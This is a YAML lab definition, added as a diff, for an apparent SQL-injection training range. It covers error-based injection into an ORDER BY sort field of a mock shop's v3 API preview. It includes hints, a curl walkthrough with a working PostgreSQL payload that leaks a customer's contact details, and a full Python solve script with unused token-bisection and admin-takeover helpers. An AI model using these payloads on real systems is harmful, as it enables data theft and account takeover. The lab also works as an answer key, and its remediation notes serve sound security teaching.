@@ -1,0 +1,282 @@
+# REST-VH-02 — Sorting in the v3 preview
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}. The solution script is labs/REST-VH-02/solve.py, shown as the walkthrough's last step.
+id: REST-VH-02
+order: 50
+title: Sorting in the v3 preview
+category: rest-api
+technique: error
+techniques:
+- error
+api: rest
+difficulty: Very Hard
+engine: postgres
+optional: false
+cwe:
+- CWE-89
+- CWE-209
+summary: A version you select by media type, a sort field without spaces or quotes, and errors that talk.
+scenario: 'The mobile team is previewing v3 of the API on the same paths as v2: clients opt in with a vendor media type
+  in the Accept header. The preview adds a sort parameter of field:direction pairs. Field names are checked for spaces and
+  quotes, and the preview returns RFC 9457 problem details, including the database''s message, to help early adopters.'
+objective: Read the e-mail address and phone number of the customer Dana Whitfield.
+application:
+  feature: api.v3.products_sort
+  feature_name: 'Mobile API v3 preview: product sort'
+  route: GET /api/v2/products (v3 preview)
+  parameter: sort (field names of each field:direction pair)
+  query_context: Identifier after p. in ORDER BY p.… ASC|DESC; no whitespace or quotes; PostgreSQL; errors in problem+json
+    detail
+  verbose_errors: true
+  entry_point: /api/docs/
+completion:
+  validator: customer_record_disclosed
+  condition: A response of this lab instance contained Dana Whitfield's e-mail address and phone number, which you did not
+    send.
+  evidence: The query layer records what each injected statement returned; a result or an error message holding both of
+    this instance's random contact details completes the lab.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened, and Python 3 for the script.
+- ERR-01 and REST-05 help.
+learning_objectives:
+- Find a version of an API that is selected by media type rather than by path.
+- Inject into an ORDER BY identifier without spaces, quotes, commas or colons.
+- Use PostgreSQL's comments and dollar quoting, and a failing cast, to read data through an error.
+accounts: []
+hints:
+- Read everything in <code>/api/docs/</code>. Not every version of an API lives under its own path.
+- In the preview, sort by a field that does not exist and read the problem details.
+- PostgreSQL treats <code>/**/</code> as whitespace and <code>$$text$$</code> as a string. Casting text to an integer fails
+  and quotes the text in the message.
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the shop answers from the live store, not your lab.'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'The changelog''s 2.5.0 entry announces a v3 preview on the same paths, selected by <code>Accept: application/vnd.nexamart.v3+json</code>,
+      with a <code>sort=field:direction</code> parameter and problem details.'
+    code: curl -s "$SHOP/api/docs/CHANGELOG.md" | head -8
+  - text: 'With the preview''s media type, an unknown field answers 500 with the database''s message: the field is pasted
+      after <code>p.</code> in <code>ORDER BY</code>. Spaces and quotes answer 400, and the value is split on commas and
+      colons.'
+    code: |-
+      V3='Accept: application/vnd.nexamart.v3+json'
+      curl -s -b "$C" -H "$V3" "$SHOP/api/v2/products?sort=price:desc" | head -c 300; echo
+      curl -s -b "$C" -H "$V3" "$SHOP/api/v2/products?sort=nope:asc"
+      # {"detail": "column p.nope does not exist ...", "status": 500, "title": "Query failed", ...}
+  - text: Make the sort expression a sum with a cast that fails. <code>/**/</code> replaces the spaces and <code>$$…$$</code>
+      the quotes; the <code>+</code> must be sent as <code>%2B</code>, which <code>--data-urlencode</code> does. The detail
+      holds the e-mail address and the phone number. Solved.
+    code: |-
+      curl -s -b "$C" -H "$V3" -G "$SHOP/api/v2/products" --data-urlencode 'sort=price+CAST((SELECT/**/email||$$/$$||phone/**/FROM/**/users/**/WHERE/**/last_name=$$Whitfield$$)AS/**/int):asc'
+      # "detail": "invalid input syntax for type integer: \"dana.whitfield.…@example.org/+1-720-555-01…\""
+  - text: The complete solution script (<code>labs/REST-VH-02/solve.py</code>, standard library only). It repeats every
+      step above against the launched lab and prints what it recovered.
+    code: |
+      #!/usr/bin/env python3
+      """REST-VH-02: Sorting in the v3 preview. Complete solution script.
+
+      Reads Dana Whitfield's e-mail address and phone number through the v3 preview of the product list, which is
+      selected by media type. Its sort field is pasted into ORDER BY; spaces, quotes, commas and colons are not
+      available, so the payload uses PostgreSQL comments and dollar quoting and makes a cast fail with the data.
+
+      Usage: python3 solve.py --shop http://127.0.0.1:8380 --cookie '<nexamart_session of the launched tab>'
+
+      Standard library only, no internet needed; runs in under a minute.
+      """
+      import argparse
+      import http.cookies
+      import json
+      import re
+      import sys
+      import time
+      import urllib.error
+      import urllib.parse
+      import urllib.request
+
+      LEARNER = ("casey.morgan", "NexaShop!24")
+      NEW_PASSWORD = "Takeover-Pass-2024!"
+      TOKEN_ALPHABET = "0123456789abcdefghijklmnopqrstuvwxyz"  # reset tokens: 20 lowercase letters and digits
+
+
+      class Failed(Exception):
+          """A step did not answer as the vulnerable build does (for example on the patched build)."""
+
+
+      class _NoRedirect(urllib.request.HTTPRedirectHandler):
+          def redirect_request(self, *args, **kwargs):
+              return None
+
+
+      class Shop:
+          """A small HTTP client for the shop: keeps its cookies and does not follow redirects."""
+
+          def __init__(self, base: str, cookie: str):
+              self.base = base.rstrip("/")
+              self.cookies = {"nexamart_session": cookie}
+              self.opener = urllib.request.build_opener(_NoRedirect)
+
+          def request(self, method, path, body=None, headers=None):
+              headers = dict(headers or {})
+              headers["Cookie"] = "; ".join(f"{k}={v}" for k, v in self.cookies.items())
+              if isinstance(body, str):
+                  body = body.encode("utf-8")
+              req = urllib.request.Request(self.base + path, data=body, headers=headers, method=method)
+              try:
+                  with self.opener.open(req, timeout=60) as r:
+                      status, hdrs, data = r.status, r.headers, r.read()
+              except urllib.error.HTTPError as e:
+                  status, hdrs, data = e.code, e.headers, e.read()
+              for raw in hdrs.get_all("Set-Cookie") or []:
+                  jar = http.cookies.SimpleCookie()
+                  jar.load(raw)
+                  self.cookies.update({name: morsel.value for name, morsel in jar.items()})
+              return status, {k.lower(): v for k, v in hdrs.items()}, data.decode("utf-8", "replace")
+
+
+      def call(shop, method, path, key=None, body=None, headers=None):
+          """One API request; JSON bodies are encoded here. Returns (status, headers, parsed JSON or None, text)."""
+          headers = dict(headers or {})
+          if key:
+              headers["Authorization"] = f"Bearer {key}"
+          if body is not None and not isinstance(body, (str, bytes)):
+              body = json.dumps(body)
+              headers.setdefault("Content-Type", "application/json")
+          status, hdrs, text = shop.request(method, path, body, headers)
+          try:
+              data = json.loads(text)
+          except ValueError:
+              data = None
+          return status, hdrs, data, text
+
+
+      def post_form(shop, path, fields, page=None):
+          status, _, html = shop.request("GET", page or path)
+          m = re.search(r'name="csrf_token" value="([^"]+)"', html)
+          if not m:
+              raise Failed(f"no form on {page or path} (HTTP {status})")
+          body = urllib.parse.urlencode(dict(fields, csrf_token=m.group(1)))
+          return shop.request("POST", path, body, {"Content-Type": "application/x-www-form-urlencoded"})
+
+
+      def sign_in(shop, username, password):
+          status, headers, _ = post_form(shop, "/account/login", {"username": username, "password": password})
+          if status != 302:
+              raise Failed(f"could not sign in as {username}")
+          return headers.get("location", "")
+
+
+      def api_key(shop):
+          """The signed-in account's API key, from the account page."""
+          _, _, html = shop.request("GET", "/account")
+          m = re.search(r'value="(nxk_[0-9]+_[0-9a-f]{24})"', html)
+          if not m:
+              raise Failed("no API key on the account page")
+          return m.group(1)
+
+
+      def bisect(oracle, alphabet=TOKEN_ALPHABET, length=20):
+          """Read a secret one character at a time; oracle(position, code) answers: is that character's code > code?"""
+          out = ""
+          for pos in range(1, length + 1):
+              lo, hi = 0, len(alphabet) - 1
+              while lo < hi:
+                  mid = (lo + hi) // 2
+                  if oracle(pos, ord(alphabet[mid])):
+                      lo = mid + 1
+                  else:
+                      hi = mid
+              out += alphabet[lo]
+              print(f"  {pos:2d}/{length} {out}", file=sys.stderr)
+          return out
+
+
+      def take_over(shop, token):
+          """Use the reset token, choose a new password and sign in as administrator."""
+          page = f"/account/reset-password?token={token}"
+          if 'name="confirm"' not in shop.request("GET", page)[2]:
+              raise Failed(f"the reset page rejected the token {token!r}")
+          status, _, _ = post_form(shop, "/account/reset-password",
+                                   {"token": token, "password": NEW_PASSWORD, "confirm": NEW_PASSWORD}, page=page)
+          if status != 302:
+              raise Failed("the new password was not accepted")
+          if "/admin" not in sign_in(shop, "administrator", NEW_PASSWORD):
+              raise Failed("signed in, but not to the back office")
+
+
+      def main(solve):
+          parser = argparse.ArgumentParser(description=__doc__.splitlines()[0])
+          parser.add_argument("--shop", default="http://127.0.0.1:8380", help="the shop's URL (default: %(default)s)")
+          parser.add_argument("--cookie", required=True, help="the nexamart_session cookie of the tab the lab opened")
+          parser.add_argument("--collab", default="", help="your collaborator domain, from the lab page (out-of-band labs)")
+          args = parser.parse_args()
+          started = time.monotonic()
+          try:
+              result = solve(Shop(args.shop, args.cookie), args)
+          except Failed as exc:
+              sys.exit(f"Failed: {exc}")
+          print(f"Done in {time.monotonic() - started:.0f} s: {result}")
+
+
+      V3 = {"Accept": "application/vnd.nexamart.v3+json"}
+
+
+      def products(shop, sort):
+          query = urllib.parse.urlencode({"sort": sort})
+          status, _, data, _ = call(shop, "GET", "/api/v2/products?" + query, headers=V3)
+          return status, data or {}
+
+
+      def solve(shop, args):
+          # 1. The changelog announces the v3 preview: same path, selected by the Accept header.
+          if "vnd.nexamart.v3+json" not in shop.request("GET", "/api/docs/CHANGELOG.md")[2]:
+              raise Failed("the changelog does not mention the v3 preview")
+          # 2. An unknown sort field shows the database's message: the field is pasted after "p." in ORDER BY.
+          status, problem = products(shop, "nope:asc")
+          print("sort=nope:asc ->", status, problem.get("detail") or problem.get("title"), file=sys.stderr)
+          if "p.nope" not in problem.get("detail", ""):
+              raise Failed("the sort field is not passed to the database")
+          # 3. No spaces or quotes: /**/ and $$...$$ instead. A failed cast to integer prints the text.
+          field = ("price+CAST((SELECT/**/email||$$/$$||phone/**/FROM/**/users/**/WHERE/**/last_name=$$Whitfield$$)"
+                   "AS/**/int)")
+          status, problem = products(shop, field + ":asc")
+          m = re.search(r'"([^"/]+@[^"/]+)/([^"]+)"', problem.get("detail", ""))
+          if not m:
+              raise Failed(f"no record in the error ({status})")
+          return f"Dana Whitfield: {m.group(1)}, {m.group(2)}"
+
+
+      if __name__ == "__main__":
+          main(solve)
+source_to_sink:
+- 'Source: the field part of each sort pair — sent to GET /api/v2/products with the v3 media type.'
+- 'Feature: Mobile API v3 preview: product sort.'
+- 'Defences: the value is split on commas and colons, the direction must be asc or desc, and a field containing whitespace
+  or quotes is refused with 400.'
+- While this lab runs in vulnerable mode the handler dispatches to products_sorted() in vulnerable/api_rest_hard.py; otherwise
+  the parameterised products_sorted() in repositories/api_hard.py runs.
+- 'Sink: the value is concatenated into the SQL text (ORDER BY p.<field> <direction>) and executed by Database.raw() on
+  PostgreSQL 16, as this lab''s own least-privilege account.'
+- 'Observed: the rows, or on error a problem+json body whose detail is the database''s message.'
+root_cause: An identifier from the request is concatenated into ORDER BY. Rejecting spaces and quotes is a blacklist of
+  two characters; PostgreSQL offers comments, dollar quoting and casts that do not need them. Returning the database's message
+  turns any failure into a data channel.
+remediation: The secure build maps each field through an allow-list (name, price, rating, newest) to a fixed column and
+  answers 400 with the allowed names otherwise. Never return driver messages to clients; log them with a reference instead.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the PostgreSQL 16 template, creates
+    a new least-privilege account and writes newly randomised secrets (the reset token, the staff coupon, the integration
+    keys and Dana Whitfield's contact details). The instance's generation number goes up, so any shop session still bound
+    to the old instance is signed out, and everything the chain stored (addresses, saved reports, webhooks, returns, alerts)
+    is gone. Your progress record (solved before, hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-REST-VH-02
+  vulnerable: nexamart.storefront.vulnerable.api_rest_hard.products_sorted
+  secure: nexamart.storefront.repositories.api_hard.products_sorted
+  solution_script: labs/REST-VH-02/solve.py
+regression_test: tests/test_labs.py::test_lab_is_exploitable_and_validated and ::test_secure_version_blocks_the_exploit
+  (solve.py in process), tests/test_hard_gateway.py (solve.py through the gateway)
